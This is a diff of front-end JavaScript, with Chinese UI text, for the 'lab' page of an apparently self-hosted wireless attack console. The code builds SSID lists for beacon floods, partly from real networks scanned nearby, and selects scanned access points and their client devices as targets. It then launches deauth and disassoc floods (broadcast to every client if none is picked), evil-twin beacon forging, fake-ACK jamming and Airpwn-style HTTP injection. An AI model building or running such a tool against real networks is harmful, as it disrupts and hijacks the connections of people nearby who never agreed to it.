+  'Ruijie', 'ZTE', 'Skyworth', 'iPhone', 'AndroidAP', 'DIRECT', 'HOME', 'OFFICE'];
+const WIFI_ADJ = ['Blue', 'Green', 'Maple', 'Cedar', 'Silver', 'Golden', 'Silent',
+  'Rapid', 'Bright', 'Cloud', 'River', 'Stone', 'Lucky', 'Happy', 'Smart',
+  'Fresh', 'Warm', 'Cool', 'Moon', 'Sun', 'Star', 'Ocean', 'Forest', 'Urban'];
+const WIFI_NOUN = ['Cloud', 'River', 'Harbor', 'Garden', 'House', 'Home', 'Cafe',
+  'Hotel', 'Inn', 'Plaza', 'Park', 'Bay', 'Hill', 'Lake', 'Road', 'Gate',
+  'Point', 'Zone', 'Space', 'Hub', 'Link', 'Net', 'Wave', 'Air'];
+const WIFI_SUFFIX = ['WiFi', 'Guest', '5G', '2.4G', 'Net', 'Link', 'Home', 'AP', 'Free'];
+const WIFI_CN_A = ['云', '海', '星', '光', '风', '山', '水', '花', '木', '小', '青', '暖'];
+const WIFI_CN_B = ['上小站', '边网络', '里WiFi', '城热点', '家访客', '巷互联', '湾小站', '林热点'];
+
+function wifiRandInt(n) {
+  if (window.crypto && crypto.getRandomValues) {
+    const a = new Uint32Array(1);
+    crypto.getRandomValues(a);
+    return a[0] % n;
+  }
+  return Math.floor(Math.random() * n);
+}
+function wifiPick(arr) { return arr[wifiRandInt(arr.length)]; }
+function wifiHex(n) {
+  let s = '';
+  for (let i = 0; i < n; i++) s += '0123456789ABCDEF'[wifiRandInt(16)];
+  return s;
+}
+function makeRandomSSID() {
+  const mode = wifiRandInt(8);
+  if (mode === 0) return wifiPick(WIFI_BRANDS) + '-' + wifiHex(4);
+  if (mode === 1 || mode === 5) return wifiPick(WIFI_ADJ) + wifiPick(WIFI_NOUN) + '_' + wifiPick(WIFI_SUFFIX);
+  if (mode === 2) return wifiPick(WIFI_ADJ) + '-' + wifiPick(WIFI_NOUN) + '-' + wifiHex(2);
+  if (mode === 3) return wifiPick(WIFI_CN_A) + wifiPick(WIFI_CN_B);
+  if (mode === 4) return wifiPick(WIFI_NOUN) + wifiPick(WIFI_SUFFIX) + '-' + wifiHex(2);
+  if (mode === 6) return wifiPick(WIFI_ADJ) + wifiPick(WIFI_NOUN) + wifiHex(2);
+  return 'WX-' + wifiHex(5);
+}
+function generateRandomSSIDs(count, silent) {
+  if (labRunning) { toast('检测运行中，等结束再重新生成', 'warn'); return; }
+  count = Math.max(1, Math.min(2000, parseInt(count || '500', 10)));
+  const used = new Set();
+  const out = [];
+  let guard = 0;
+  while (out.length < count && guard < count * 60) {
+    guard++;
+    const name = makeRandomSSID().slice(0, 32);
+    const key = name.toLowerCase();
+    if (!name || used.has(key)) continue;
+    used.add(key);
+    out.push(name);
+  }
+  while (out.length < count) out.push(wifiPick(WIFI_ADJ) + wifiPick(WIFI_NOUN) + '-' + wifiHex(4) + '-' + out.length);
+  const box = document.getElementById('lab-flood-ssids');
+  if (box) box.value = out.join('\n');
+  labFloodPreset = '';
+  renderFloodPresets();
+  const hint = document.getElementById('lab-flood-preset-hint');
+  if (hint) hint.textContent = '已生成 ' + out.length + ' 个随机 SSID；持续时间使用上方「持续」输入框。';
+  const rh = document.getElementById('lab-random-hint');
+  if (rh) rh.textContent = '已生成 ' + out.length + ' 个不重复的随机 SSID。再点一次会换一批。';
+  if (!silent) toast('已生成 ' + out.length + ' 个随机 SSID', 'ok');
+}
+function generateRandomSSIDsFromUI() {
+  const el = document.getElementById('lab-random-count');
+  generateRandomSSIDs(parseInt((el && el.value) || '100', 10));
+}
+
+async function importRealSSIDs(silent) {
+  const box = document.getElementById('lab-flood-ssids');
+  const count = document.getElementById('lab-random-count');
+  const btn = document.getElementById('lab-import-real');
+  if (!box) return 0;
+  if (btn) btn.disabled = true;
+  try {
+    const [scanRes, libRes] = await Promise.all([
+      fetch('/api/scan/status').then(r => r.json()).catch(() => ({})),
+      fetch('/api/library?q=').then(r => r.json()).catch(() => ({ items: [] }))
+    ]);
+    const candidates = [];
+    (scanRes.aps || []).forEach(a => candidates.push(a));
+    (libRes.items || []).forEach(a => candidates.push(a));
+    const names = [];
+    const seen = {};
+    candidates.forEach(a => {
+      let name = String(a.essid || a.ssid || '').replace(/\u0000/g, '').trim();
+      if (!name || name.length > 32) return;
+      if (/^(AirWave|EncTest|EncMdk4|TestWiFi)/i.test(name) || name.toLowerCase() === '<hidden>') return;
+      const key = name.toLowerCase();
+      if (seen[key]) return;
+      seen[key] = true;
+      names.push({name: name, rssi: Number(a.best_rssi != null ? a.best_rssi : (a.rssi != null ? a.rssi : (a.last_rssi != null ? a.last_rssi : -100)))});
+    });
+    names.sort((a, b) => b.rssi - a.rssi);
+    if (!names.length) {
+      if (!silent) toast('没有采样到真实 SSID，请先扫描周边 WiFi', 'warn');
+      return 0;
+    }
+    const picked = names.slice(0, 200);
+    box.value = picked.map(x => x.name).join('\n');
+    if (count) count.value = String(picked.length);
+    labFloodPreset = '';
+    renderFloodPresets();
+    const hint = document.getElementById('lab-flood-preset-hint');
+    if (hint) hint.textContent = '已导入 ' + picked.length + ' 个真实采样 SSID（按信号强度排序）；仍可手动编辑。';
+    if (!silent) toast('已导入 ' + picked.length + ' 个真实采样 SSID', 'ok');
+    return picked.length;
+  } catch (e) {
+    if (!silent) toast('导入真实 SSID 失败：' + (e && e.message ? e.message : e), 'err');
+    return 0;
+  } finally {
+    if (btn) btn.disabled = false;
+  }
+}
+async function loadPublicSSIDs(silent) {
+  const box = document.getElementById('lab-flood-ssids');
+  const count = document.getElementById('lab-random-count');
+  const btn = document.getElementById('lab-public-ssids');
+  if (!box) return 0;
+  const want = Math.max(1, Math.min(2000, parseInt((count && count.value) || '500', 10)));
+  if (btn) btn.disabled = true;
+  try {
+    const res = await fetch('/api/ssids/public?count=' + want);
+    const data = await res.json();
+    const items = (data.items || []).map(x => String(x.ssid || '').trim()).filter(Boolean);
+    if (!items.length) {
+      if (!silent) toast('公开 SSID 数据集为空', 'warn');
+      return 0;
+    }
+    box.value = items.join('\n');
+    if (count) count.value = String(items.length);
+    labFloodPreset = '';
+    renderFloodPresets();
+    const hint = document.getElementById('lab-flood-preset-hint');
+    if (hint) hint.textContent = '已从公开库导入 ' + items.length + ' 个真实 SSID（' + (data.source || 'WiGLE') + '）；仍可手动编辑。';
+    if (!silent) toast('已导入 ' + items.length + ' 个公开库真实 SSID', 'ok');
+    return items.length;
+  } catch (e) {
+    if (!silent) toast('公开库导入失败：' + (e && e.message ? e.message : e), 'err');
+    return 0;
+  } finally {
+    if (btn) btn.disabled = false;
+  }
+}
+function setFloodCount(n) {
+  const el = document.getElementById('lab-random-count');
+  if (el) el.value = String(n);
+  clearFloodPreset();
+  loadPublicSSIDs(true).then(count => {
+    if (count) toast('已载入 ' + count + ' 个公开库真实 SSID', 'ok');
+  });
+}
+function setFloodDuration(seconds) {
+  const el = document.getElementById('lab-seconds');
+  if (el) el.value = String(seconds);
+  clearFloodPreset();
+  toast('Beacon Flood 持续时间设为 ' + seconds + ' 秒', 'ok');
+}
+
+// ---------- 信道选择：2.4G / 5G 非 DFS / 5G DFS 52–144 ----------
+let labDfsEnabled = true;
+const LAB_CH_24 = [1, 2, 3, 4, 5, 6, 7, 8, 9, 10, 11, 12, 13];
+const LAB_CH_5G = [36, 40, 44, 48, 149, 153, 157, 161, 165];
+const LAB_CH_DFS = [52, 56, 60, 64, 100, 104, 108, 112, 116, 120, 124, 128, 132, 136, 140, 144];
+
+function isDfsChannel(ch) {
+  return LAB_CH_DFS.indexOf(parseInt(ch, 10)) >= 0;
+}
+
+function renderLabChannelOptions() {
+  const sel = document.getElementById('lab-channel');
+  if (!sel) return;
+  const current = parseInt(sel.value || '6', 10);
+  const groups = [
+    ['2.4G · CH1–13', LAB_CH_24],
+    ['5G 非 DFS · CH36–165', LAB_CH_5G]
+  ];
+  if (labDfsEnabled) groups.push(['5G DFS · CH52–144', LAB_CH_DFS]);
+  sel.innerHTML = '<option value="0">随机信道</option>' + groups.map(function (g) {
+    return '<optgroup label="' + g[0] + '">' + g[1].map(function (ch) {
+      return '<option value="' + ch + '">CH' + ch + '</option>';
+    }).join('') + '</optgroup>';
+  }).join('');
+  const allowed = LAB_CH_24.concat(LAB_CH_5G, labDfsEnabled ? LAB_CH_DFS : []);
+  if (current === 0) {
+    sel.value = '0';
+  } else {
+    sel.value = String(allowed.indexOf(current) >= 0 ? current : 36);
+  }
+  updateLabDfsButton();
+}
+
+function updateLabDfsButton() {
+  const btn = document.getElementById('lab-dfs-toggle');
+  const hint = document.getElementById('lab-channel-hint');
+  if (btn) {
+    btn.textContent = 'DFS 52–144 · ' + (labDfsEnabled ? '开' : '关');
+    btn.style.borderColor = labDfsEnabled ? 'rgba(56,189,248,.55)' : 'var(--border)';
+    btn.style.color = labDfsEnabled ? '#7dd3fc' : 'var(--text3)';
+    btn.style.background = labDfsEnabled ? 'rgba(56,189,248,.10)' : 'var(--bg2)';
+  }
+  if (hint) hint.textContent = labDfsEnabled
+    ? '随机=每次启动随机非 DFS 信道 · 2.4G：1 / 6 / 11 · 5G：36 / 149 · DFS：52–64、100–144'
+    : '随机=每次启动随机非 DFS 信道 · 2.4G：1 / 6 / 11 · 5G：36 / 149 · DFS 已隐藏';
+}
+
+function toggleLabDfs() {
+  labDfsEnabled = !labDfsEnabled;
+  const sel = document.getElementById('lab-channel');
+  if (!labDfsEnabled && sel && isDfsChannel(sel.value)) sel.value = '36';
+  renderLabChannelOptions();
+  clearFloodPreset();
+  toast(labDfsEnabled ? '已启用 DFS 52–144 信道' : '已隐藏 DFS 52–144 信道', 'ok');
+}
+
+function setLabChannelValue(ch) {
+  const sel = document.getElementById('lab-channel');
+  if (!sel) return;
+  const n = parseInt(ch, 10);
+  const v = (n === 0 ? '0' : String(n || 6));
+  const exists = Array.prototype.some.call(sel.options, function (o) { return o.value === v; });
+  if (!exists && isDfsChannel(v)) {
+    labDfsEnabled = true;
+    renderLabChannelOptions();
+  }
+  sel.value = v;
+}
+
+function labCapMeta(frame) {
+  if (frame === 'passive') {
+    return {
+      name: '被动观测', state: '已实现',
+      desc: 'monitor 只接收不发送，统计 Beacon、Probe Response、Deauth、Disassoc、Action 以及控制帧；用于先确认空口上实际有什么。',
+      target: '建议选择目标 AP 以锁定信道；不选则使用手动信道。',
+      effect: '输出帧类型计数和 Deauth / Disassoc / Action 事件。',
+      needs: {target: false, sta: false, ssid: false, channel: true, flood: false}
+    };
+  }
+  const info = LAB_FRAME_INFO[frame] || {};
+  const needs = info.needs || {
+    target: true,
+    sta: ['probe_response', 'deauth', 'disassoc', 'csa_action', 'rts', 'cts', 'ack', 'bar', 'ba', 'pspoll', 'delba', 'airpwn'].includes(frame),
+    ssid: ['probe', 'probe_response', 'beacon', 'csa', 'quiet', 'tim'].includes(frame),
+    channel: true,
+    flood: frame === 'beacon_flood'
+  };
+  return Object.assign({needs: needs, state: frame === 'prins' ? '硬件不支持' : '已实现'}, info);
+}
+
+function renderLabCards() {
+  const el = document.getElementById('lab-cards');
+  if (!el) return;
+  el.innerHTML = LAB_CARD_ORDER.map(frame => {
+    const c = labCapMeta(frame);
+    const stateColor = c.state === '已实现' ? '#4ade80' : (c.state === '硬件不支持' ? '#f87171' : '#fbbf24');
+    return '<div onclick="openLabCap(\'' + frame + '\')" '
+      + 'title="' + escapeHtml(c.desc || '').replace(/"/g, '&quot;') + '" '
+      + 'style="cursor:pointer;border:1px solid var(--border);border-radius:10px;padding:14px;background:var(--bg3);transition:border-color .15s,transform .15s;" '
+      + 'onmouseover="this.style.borderColor=\'#22d3ee\';this.style.transform=\'translateY(-1px)\'" '
+      + 'onmouseout="this.style.borderColor=\'var(--border)\';this.style.transform=\'none\'">'
+      + '<div style="display:flex;align-items:center;gap:8px;margin-bottom:7px;">'
+      + '<span style="font-size:14px;font-weight:600;color:var(--text);">' + escapeHtml(c.name || frame) + '</span>'
+      + '<span class="badge" style="margin-left:auto;background:var(--bg2);color:' + stateColor + ';font-size:10px;">' + escapeHtml(c.state || '') + '</span>'
+      + '</div>'
+      + '<div style="font-size:12px;color:var(--text2);line-height:1.65;min-height:58px;">' + escapeHtml(c.desc || '') + '</div>'
+      + '<div style="margin-top:9px;line-height:1.9;">' + labCondHtml(frame) + '</div>'
+      + '</div>';
+  }).join('');
+}
+
+function openLabCap(frame) {
+  if (labRunning) { toast('检测运行中，等结束再切换能力', 'warn'); return; }
+  labAssessMode = frame === 'channel_assessment';
+  labSelectedFrame = frame || 'passive';
+  labMode = labSelectedFrame === 'passive' ? 'passive' : 'active';
+  const c = labCapMeta(labSelectedFrame);
+  document.getElementById('lab-detail').style.display = 'block';
+  document.getElementById('lab-detail-title').textContent = c.name || labSelectedFrame;
+  document.getElementById('lab-detail-state').textContent = '状态：' + (c.state || '未知');
+  document.getElementById('lab-detail-state').style.color =
+    c.state === '已实现' ? '#4ade80' : (c.state === '硬件不支持' ? '#f87171' : '#fbbf24');
+  document.getElementById('lab-detail-desc').innerHTML =
+    '<div style="color:var(--text);">' + escapeHtml(c.desc || '') + '</div>'
+    + '<div style="color:var(--text2);margin-top:5px;">目标要求：' + escapeHtml(c.target || '') + '</div>'
+    + '<div style="color:var(--text2);">' + escapeHtml(c.effect || '') + '</div>';
+  document.getElementById('lab-detail-meta').innerHTML =
+    '<span style="color:var(--text3);">运行条件：</span>' + labCondHtml(labSelectedFrame);
+  const condText = labCapConditions(labSelectedFrame).join(' ');
+  const needs = c.needs || {};
+  const apOptional = !needs.target || condText.indexOf('AP 可选') >= 0 || condText.indexOf('AP/STA 可选') >= 0;
+  const staRequired = condText.indexOf('需 AP + STA') >= 0 || condText.indexOf('需 STA') >= 0;
+  const show = (id, yes) => { const e = document.getElementById(id); if (e) e.style.display = yes ? '' : 'none'; };
+  const isAssess = labSelectedFrame === 'channel_assessment';
+  show('lab-field-target', !needs.flood || isAssess);
+  show('lab-field-assess-bssid', isAssess);
+  show('lab-field-assess-engine', isAssess);
+  if (isAssess) {
+    const ab = document.getElementById('lab-assess-bssid');
+    if (ab) ab.value = (labSelectedAp() || {}).bssid || '';
+    const sec = document.getElementById('lab-seconds');
+    if (sec) sec.value = '20';
+    const rateEl = document.getElementById('lab-flood-rate');
+    if (rateEl) rateEl.value = '1000';
+  }
+  if (needs.flood) {
+    const target = document.getElementById('lab-target');
+    if (target) target.value = '';
+  }
+  show('lab-field-sta', !!needs.sta);
+  show('lab-field-ssid', !!needs.ssid && !needs.flood);
+  show('lab-field-channel', !!needs.channel);
+  show('lab-field-seconds', true);
+  show('lab-field-flood', !!needs.flood);
+  if (needs.flood) {
+    const box = document.getElementById('lab-flood-ssids');
+    if (!labFloodPreset && box && !box.value.trim()) {
+      const ch = document.getElementById('lab-channel');
+      const rnd = document.getElementById('lab-flood-random');
+      if (ch) ch.value = '6';
+      if (rnd) rnd.checked = true;
+      generateRandomSSIDs(100, true);
+      // 优先用本机历史扫描/当前扫描到的真实 SSID 覆盖随机名单；没有样本则保留随机名单
+      loadPublicSSIDs(true);
+    } else {
+      renderFloodPresets();
+    }
+  }
+  const req = document.getElementById('lab-target-req');
+  if (req) {
+    req.textContent = apOptional ? '可选' : '必选';
+    req.style.color = apOptional ? 'var(--text3)' : '#f87171';
+  }
+  const staReq = document.getElementById('lab-sta-req');
+  if (staReq) {
+    staReq.textContent = staRequired ? '必选' : '可选';
+    staReq.style.color = staRequired ? '#f87171' : 'var(--text3)';
+  }
+  const btn = document.getElementById('lab-btn');
+  btn.disabled = labSelectedFrame === 'prins';
+  btn.textContent = labSelectedFrame === 'prins' ? '本机不支持 PrInS' : ('开始 ' + (c.name || '检测'));
+  btn.title = labSelectedFrame === 'prins'
+    ? 'MT7612U 没有 SDR/PHY preamble 发射能力，无法执行'
+    : ('开始 ' + (c.name || '检测') + '；运行中会锁定按钮，结束后查看实时计数和结果评估');
+  document.getElementById('lab-detail-hint').textContent =
+    labSelectedFrame === 'prins' ? '需要 SDR/PHY preamble 发射能力，MT7612U 无法执行。' :
+    (needs.flood ? 'Beacon Flood 不需要目标 AP，也不使用目标 AP 的 BSSID；填信道和 SSID 列表即可。' : '参数名悬停可查看说明和推荐取值。');
+  document.getElementById('lab-status').className = 'status-box status-idle';
+  document.getElementById('lab-status').innerHTML = '<span>参数就绪，点击上方按钮开始</span>';
+  document.getElementById('lab-summary').textContent = '';
+  document.getElementById('lab-assessment').innerHTML = '';
+  document.getElementById('lab-frames').innerHTML = '';
+  document.getElementById('lab-events').innerHTML = '';
+  document.getElementById('lab-txlog').innerHTML = '';
+  document.getElementById('lab-responses').innerHTML = '';
+  document.getElementById('lab-progress-wrap').style.display = 'none';
+  document.getElementById('lab-detail').scrollIntoView({behavior: 'smooth', block: 'start'});
+}
+
+function closeLabDetail() {
+  if (labRunning) { toast('检测运行中，等结束再返回', 'warn'); return; }
+  document.getElementById('lab-detail').style.display = 'none';
+}
+
+function onLabTargetChange() {
+  const ap = labSelectedAp();
+  if (ap) {
+    const ch = document.getElementById('lab-channel');
+    const ssid = document.getElementById('lab-ssid');
+    if (ch && ap.channel) setLabChannelValue(ap.channel);
+    if (ssid && !ssid.value && ap.essid) ssid.placeholder = '留空使用 ' + ap.essid;
+  }
+  renderLabStaList();
+  renderLabMatrix();
+}
+
+function updateLabFrameHelp() {
+  // 旧下拉框已移除；保留空实现兼容旧调用点。
+}
+
+function labFrameName(frame) {
+  return (LAB_FRAME_INFO[frame] || {}).name || (frame === 'passive' ? '被动观测' : frame || 'Probe Request');
+}
+
+function syncLabModeUI() {
+  const btn = document.getElementById('lab-btn');
+  if (btn && !labRunning) {
+    const c = labCapMeta(labSelectedFrame);
+    btn.disabled = labSelectedFrame === 'prins';
+    btn.textContent = labSelectedFrame === 'prins' ? '本机不支持 PrInS' : ('开始 ' + (c.name || '检测'));
+    btn.title = labSelectedFrame === 'prins'
+      ? 'MT7612U 没有 SDR/PHY preamble 发射能力，无法执行'
+      : ('开始 ' + (c.name || '检测') + '；运行中会锁定按钮，结束后查看实时计数和结果评估');
+  }
+}
+
+function setLabMode(mode) {
+  if (labRunning) { toast('检测运行中，等结束再切换模式', 'warn'); return; }
+  openLabCap(mode === 'passive' ? 'passive' : 'probe');
+}
+
+function loadLab() {
+  renderLabCards();
+  renderFloodPresets();
+  renderLabTargets();
+  renderLabMatrix();
+  syncLabModeUI();
+  pollLab();
+  pollPhy();
+}
+
+function renderLabTargets() {
+  const sel = document.getElementById('lab-target');
+  if (!sel) return;
+  const prev = sel.value;
+  const aps = Array.isArray(lastScanAps) ? lastScanAps : [];
+  let html = '<option value="">选择扫描到的 AP（或先扫描）</option>';
+  aps.forEach(ap => {
+    const label = (ap.essid || '<隐藏 SSID>') + ' · ' + ap.bssid + ' · CH ' + ap.channel
+      + (ap.protocol ? ' · ' + ap.protocol : '') + (ap.pmf ? ' · PMF ' + ap.pmf : '');
+    html += '<option value="' + escapeHtml(ap.bssid) + '">' + escapeHtml(label) + '</option>';
+  });
+  sel.innerHTML = html;
+  if (prev && aps.some(a => a.bssid === prev)) sel.value = prev;
+  renderLabStaList();
+}
+
+function labSelectedAp() {
+  const sel = document.getElementById('lab-target');
+  const bssid = sel ? sel.value : '';
+  return (Array.isArray(lastScanAps) ? lastScanAps : []).find(a => a.bssid === bssid) || null;
+}
+
+function labApClients(ap) {
+  if (!ap || !ap.clients) return [];
+  if (Array.isArray(ap.clients)) {
+    return ap.clients.map(c => (typeof c === 'object' ? c : {mac: c})).filter(c => c && c.mac);
+  }
+  if (typeof ap.clients === 'object') {
+    return Object.keys(ap.clients).map(mac => {
+      const c = ap.clients[mac];
+      return Object.assign({}, (c && typeof c === 'object') ? c : {}, {mac: (c && c.mac) || mac});
+    }).filter(c => c && c.mac);
+  }
+  return [];
+}
+
+function labStaLabel(c) {
+  const mac = String(c.mac || '').toUpperCase();
+  const vendor = c.vendor || c.device_type_label || '';
+  const rssi = Number(c.power != null ? c.power : c.rssi);
+  const signal = Number.isFinite(rssi) && rssi > -95 && rssi !== -1 ? (' · ' + rssi + ' dBm') : '';
+  return mac + (vendor ? (' · ' + vendor) : '') + signal;
+}
+
+function renderLabStaList() {
+  const sel = document.getElementById('lab-sta');
+  if (!sel) return;
+  const prev = (sel.value || '').toLowerCase();
+  const ap = labSelectedAp();
+  const clients = labApClients(ap)
+    .slice()
+    .sort((a, b) => {
+      const pa = Number(a.power != null ? a.power : a.rssi);
+      const pb = Number(b.power != null ? b.power : b.rssi);
+      const va = Number.isFinite(pa) && pa > -95 && pa !== -1 ? pa : -999;
+      const vb = Number.isFinite(pb) && pb > -95 && pb !== -1 ? pb : -999;
+      return vb - va;
+    });
+  let html = '<option value="">广播（留空）</option>';
+  if (clients.length) {
+    clients.forEach(c => {
+      const mac = String(c.mac || '').toLowerCase();
+      html += '<option value="' + escapeHtml(mac) + '">' + escapeHtml(labStaLabel(c)) + '</option>';
+    });
+  } else {
+    html += '<option value="" disabled>当前 AP 还没有捕获到客户端</option>';
+  }
+  sel.innerHTML = html;
+  if (prev && clients.some(c => String(c.mac || '').toLowerCase() === prev)) sel.value = prev;
+}
+
+function pmfLabel(pmf) {
+  if (pmf === 'required') return '<span class="badge badge-green">required（强制）</span>';
+  if (pmf === 'capable') return '<span class="badge badge-yellow">capable（可选）</span>';
+  if (pmf === 'none') return '<span class="badge badge-red">none（未启用）</span>';
+  return '<span class="badge" style="background:var(--bg3);color:var(--text2)">unknown</span>';
+}
+
+function tierBadge(ap) {
+  const t = ap.tier || '';
+  const map = {
+    A0_CRACKED: ['A0', 'badge-green'],
+    A1_WEP: ['A1', 'badge-red'],
+    B1_WPA3过渡: ['B1', 'badge-purple'],
+    B2_TKIP: ['B2', 'badge-yellow'],
+    C1_仅无PMF: ['C1', 'badge-blue'],
+    D_无标记: ['D', ''],
+    X_OPEN: ['X', '']
+  };
+  const m = map[t];
+  if (!m) return '';
+  const cls = m[1] ? 'badge ' + m[1] : 'badge';
+  return ' <span class="' + cls + '" title="' + escapeHtml(ap.tier_label || t) + '">' + m[0] + '</span>';
+}
+
+function renderLabMatrix() {
+  const el = document.getElementById('lab-matrix');
+  if (!el) return;
+  const ap = labSelectedAp();
+  if (!ap) {
+    el.innerHTML = '<div class="empty-state" style="padding:16px 0;"><div>先在扫描页发现 AP，或扫描后在下方选择目标</div></div>';
+    return;
+  }
+  const pmf = ap.pmf || 'unknown';
+  const pmfProtected = pmf === 'required';
+  const pmfOpen = pmf === 'none';
+  const pmfText = pmfProtected ? '受 PMF 保护' : (pmfOpen ? '未强制 PMF，可空口发送' : '未知，需先确认 PMF');
+  const rows = [
+    ['Probe Request / Response', '可空口发送', 'Probe Response 需要目标 STA 或广播'],
+    ['Deauth / Disassoc', pmfText, '管理帧；PMF 强制后失效'],
+    ['Beacon 伪造（evil twin）', pmfOpen || pmf === 'unknown' ? '可空口发送' : '可发送，但客户端是否接受另说', '前关联帧，不需要密钥'],
+    ['CSA Beacon / CSA Action', pmfText, 'Beacon IE 或 Spectrum Management Action；PMF 强制后受保护'],
+    ['Quiet / TIM Beacon', '可空口发送', 'Beacon IE；依赖客户端解析'],
+    ['PS-Poll 伪造', '可发，需有效 AID/上下文', '控制帧；AP 可能忽略'],
+    ['DELBA 伪造', '本机格式未验证', '依赖厂商/BA 上下文'],
+    ['RTS / CTS NAV 保留', '可发，需 SIFS 内时序', '控制帧无认证；单帧最长 32767 µs'],
+    ['伪造 ACK（covert jamming）', '可发，需 SIFS 内时序', '控制帧，不需要密钥'],
+    ['BAR / BA 瘫痪', '可发，需有效 SN/上下文', '部分 AP 需先嗅探有效序列号'],
+    ['PHY preamble 注入（PrInS）', '本机不可验证', '需要 SDR；MT7612U 不支持'],
+    ['Airpwn 式 HTTP 响应注入', '半无凭据', '需先嗅探 HTTP 请求并抢在服务器前发出'],
+  ];
+  let html = '<table><thead><tr><th>能力</th><th>当前目标判定</th><th>前提 / 边界</th></tr></thead><tbody>';
+  rows.forEach(r => {
+    html += '<tr><td style="font-weight:500">' + escapeHtml(r[0]) + '</td><td>' + escapeHtml(r[1]) + '</td><td style="color:var(--text2);font-size:12px">' + escapeHtml(r[2]) + '</td></tr>';
+  });
+  html += '</tbody></table>';
+  html += '<div style="margin-top:10px;font-size:12px;color:var(--text2);line-height:1.8;">目标：'
+    + escapeHtml((ap.essid || '<隐藏 SSID>') + ' / ' + ap.bssid + ' / CH ' + ap.channel)
+    + ' · 协议 ' + escapeHtml(ap.protocol || '未检测') + ' · PMF ' + pmfLabel(pmf)
+    + '</div>';
+  el.innerHTML = html;
+}
+
+async function stopLab() {
+  try {
+    const endpoint = labAssessMode ? '/api/lab/assess/stop' : '/api/lab/stop';
+    const r = await fetch(endpoint, {method: 'POST', headers: {'Content-Type': 'application/json'}, body: '{}'});
+    const d = await r.json().catch(() => ({}));
+    toast(d.message || (r.ok ? '已请求停止' : '停止失败'), r.ok ? 'ok' : 'warn');
+  } catch (e) {
+    toast('停止请求失败：' + e, 'error');
+  }
+}
+async function startLab() {
+  if (isScanning) {
+    toast('先停止扫描，再做实验室检测', 'warn');
+    return;
+  }
+  const ap = labSelectedAp();
+  const btn = document.getElementById('lab-btn');
+  const frame = labSelectedFrame || 'passive';
+  labAssessMode = frame === 'channel_assessment';
+  if (frame === 'prins') {
+    toast('PrInS 需要 SDR；本机 MT7612U 不支持', 'warn');
+    return;
+  }
+  const secs = Math.max(5, Math.min(3600, parseInt(document.getElementById('lab-seconds').value || '300', 10) || 300));
+  const channel = parseInt((document.getElementById('lab-channel') || {}).value || (ap && ap.channel) || '0', 10);
+  const sta = ((document.getElementById('lab-sta') || {}).value || '').trim();
+  const needTarget = (labCapMeta(frame).needs || {}).target;
+  if (needTarget && !ap) {
+    toast('这项能力需要先在扫描页选择目标 AP', 'warn');
+    return;
+  }
+  const condText = labCapConditions(frame).join(' ');
+  const staRequired = condText.indexOf('需 AP + STA') >= 0 || condText.indexOf('需 STA') >= 0;
+  if (staRequired && !sta) {
+    toast('这项能力需要目标 STA，先在目标 AP 下选择客户端', 'warn');
+    return;
+  }
+  if (!channel) {
+    toast(frame === 'beacon_flood' ? '先填写 Beacon Flood 的信道' : '先选择目标 AP 或填写信道', 'warn');
+    return;
+  }
+  if (frame === 'deauth' || frame === 'disassoc') {
+    if (!sta && !confirm('未选择目标 STA，将广播发送；可能影响该 AP 下所有客户端。继续？')) return;
+  }
+  if (frame === 'channel_assessment') {
+    const ssidList = (document.getElementById('lab-flood-ssids').value || '').trim();
+    if (!ssidList) {
+      toast('同信道评估至少需要 SSID 列表；先载入公开库或生成随机 SSID', 'warn');
+      return;
+    }
+    const bssid = ((document.getElementById('lab-assess-bssid') || {}).value || '').trim()
+      || (ap && ap.bssid) || '';
+    const payload = {
+      mode: 'active', frame: 'channel_assessment',
+      channel: channel, seconds: secs, bssid: bssid,
+      ssids: ssidList,
+      rate: parseInt((document.getElementById('lab-flood-rate') || {}).value || '1000', 10),
+      engine: ((document.getElementById('lab-assess-engine') || {}).value || 'data'),
+      fill_mode: 1
+    };
+    btn.disabled = true;
+    let ra;
+    try {
+      ra = await fetch('/api/lab/assess/start', {
+        method: 'POST', headers: {'Content-Type': 'application/json'},
+        body: JSON.stringify(payload)
+      });
+    } catch (e) {
+      btn.disabled = false;
+      toast('同信道评估请求失败：' + e, 'error');
+      return;
+    }
+    const da = await ra.json().catch(() => ({}));
+    if (!ra.ok) {
+      btn.disabled = false;
+      toast(da.detail || da.error || '同信道评估启动失败', 'error');
+      return;
+    }
+    labRunning = true;
+    labAssessMode = true;
+    labMode = 'active';
+    const stopBtnA = document.getElementById('lab-stop-btn');
+    if (stopBtnA) stopBtnA.style.display = 'inline-block';
+    document.getElementById('lab-status').innerHTML = '<span class="spinner"></span> 同信道压制评估 · CH ' + channel
+      + ' · 基线 ' + secs + ' 秒前后各抓一段...';
+    document.getElementById('lab-summary').textContent = '';
+    document.getElementById('lab-assessment').innerHTML = '';
+    document.getElementById('lab-frames').innerHTML = '';
+    document.getElementById('lab-events').innerHTML = '';
+    document.getElementById('lab-txlog').innerHTML = '';
+    document.getElementById('lab-responses').innerHTML = '';
+    document.getElementById('lab-progress-wrap').style.display = 'block';
+    document.getElementById('lab-progress-bar').style.width = '0%';
+    if (labPoller) clearInterval(labPoller);
+    labPoller = setInterval(pollLab, 1000);
+    pollLab();
+    return;
+  }
+  const body = {
+    mode: frame === 'passive' ? 'passive' : 'active',
+    frame: frame === 'passive' ? 'probe' : frame,
+    channel: channel,
+    seconds: secs,
+    sta: sta
+  };
+  if (ap && ap.bssid) body.bssid = ap.bssid;
+  const ssidInput = document.getElementById('lab-ssid');
+  if (ssidInput && ssidInput.value.trim()) body.ssids = ssidInput.value.trim();
+  if (frame === 'beacon_flood') {
+    body.ssids = (document.getElementById('lab-flood-ssids').value || '').trim();
+    body.rate = parseInt(document.getElementById('lab-flood-rate').value || '100', 10);
+    body.random_bssid = !!document.getElementById('lab-flood-random').checked;
+    const engineEl = document.getElementById('lab-flood-engine');
+    body.engine = (engineEl && engineEl.value) || 'scapy';
+    if (!body.ssids) {
+      toast('Beacon Flood 至少填一个 SSID', 'warn');
+      return;
+    }
+  }
+  btn.disabled = true;
+  let r;
+  try {
+    r = await fetch('/api/lab/start', {
+      method: 'POST',
+      headers: {'Content-Type': 'application/json'},
+      body: JSON.stringify(body)
+    });
+  } catch (e) {
+    btn.disabled = false;
+    toast('实验室请求失败：' + e, 'error');
+    return;
+  }
+  const data = await r.json().catch(() => ({}));
+  if (!r.ok) {
+    btn.disabled = false;
+    toast(data.detail || data.error || '实验室检测启动失败', 'error');
+    return;
+  }
+  labRunning = true;
+  labMode = body.mode;
+  const stopBtn = document.getElementById('lab-stop-btn');
+  if (stopBtn) stopBtn.style.display = 'inline-block';
